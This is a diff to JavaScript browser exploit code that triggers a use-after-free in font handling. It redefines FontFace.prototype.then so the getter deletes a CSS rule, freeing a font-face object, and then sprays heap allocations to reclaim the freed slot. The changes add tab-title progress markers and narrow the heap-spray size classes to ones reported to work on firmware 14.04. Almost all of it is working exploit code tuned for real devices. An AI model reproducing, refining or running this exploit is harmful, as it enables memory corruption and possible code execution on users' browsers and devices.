@@ -38,6 +38,15 @@
     }
   }
 
+  /* Progress marker. The tab title is the only channel that survives a hung
+     page: writing the <pre> forces layout, which is exactly what we cannot do
+     inside the then getter. The title costs nothing and the browser chrome
+     shows it even when the document stops responding. */
+  function step(msg) {
+    lines.push(msg);
+    try { document.title = String(msg).replace(/^\s+/, ""); } catch (e) { /* ignore */ }
+  }
+
   function say(msg, cls) {
     if (!statusEl) return;
     statusEl.className = cls || "";
@@ -85,7 +94,7 @@
 
   /* Rules inserted around the UAF rule. They shape the rule array and keep the
      allocator busy; they are not the payload. */
-  var FILLER_RULES = intArg("fill", 0x20);
+  var FILLER_RULES = intArg("fill", 0x10);
   var PER_SIZE = intArg("per", 1);
   var ROUNDS = intArg("rounds", 1);
 
@@ -102,12 +111,10 @@
     3: [0x120, 0x130, 0x140, 0x150, 0x160, 0x180, 0x1a0, 0x200, 0x280]
   };
 
-  /* every fastMalloc class a CSSFontFace could plausibly live in. the struct
-     was 0x128 at 6.00 and 0xb8 from 9.00 on, so the range runs from 0x20 -- in
-     case fields were removed -- up to the 1 KB small-object ceiling. */
-  var MIX = [0x20, 0x30, 0x40, 0x50, 0x60, 0x70, 0x80]
-    .concat(SETS[1]).concat(SETS[2]).concat(SETS[3])
-    .concat([0x300, 0x380, 0x400]);
+  /* the 27 classes that completed a full run on 14.04. wider ranges died
+     inside fonts.load before printing a line, so the range stays where the
+     hardware already carried it. */
+  var MIX = SETS[1].concat(SETS[2]).concat(SETS[3]);
 
   var STATUSES = [0x7a, 0x78, 0x80, 0x70, 0x60, 0xa8, 0x120];
   var FAMILIES = ["Helvetica", "Arial", "Sans Serif", "sans-serif", "Times New Roman"];
@@ -216,6 +223,7 @@
       document.fonts.add(A);
       void A.loaded;
 
+      step("0a style");
       style = document.createElement("style");
       document.head.appendChild(style);
 
@@ -229,16 +237,21 @@
         style.sheet.insertRule(sprayRule, style.sheet.cssRules.length);
       }
 
+      step("0b layout");
       void document.body.offsetTop;
+
+      step("1 trigger");
 
       Object.defineProperty(FontFace.prototype, "then", {
         configurable: true,
         get: function () {
           if (this === A && !fired) {
             fired = true;
+            step("2 getter");
             try {
               style.sheet.deleteRule(uafIndex);
               void document.body.offsetTop;
+              step("3 freed");
 
               if (deleteFillers) {
                 for (var j = style.sheet.cssRules.length - 1; j >= 0; j--) {
@@ -249,6 +262,7 @@
                 void document.body.offsetTop;
               }
 
+              step("4 spray");
               for (var pi = 0; pi < plan.length; pi++) {
                 var size = plan[pi].size;
                 for (var c = 0; c < plan[pi].count; c++) {
@@ -275,7 +289,9 @@
         }
       });
 
+      step("5 load");
       var loaded = await withTimeout(document.fonts.load("1em a, b", "AB"), timeoutMs, "fonts.load");
+      step("6 " + (loaded.timedOut ? "timeout" : loaded.ok ? "ok" : "reject") + " " + slots.length);
 
       if (hadThen) {
         try { Object.defineProperty(FontFace.prototype, "then", oldThen); } catch (e) { /* ignore */ }
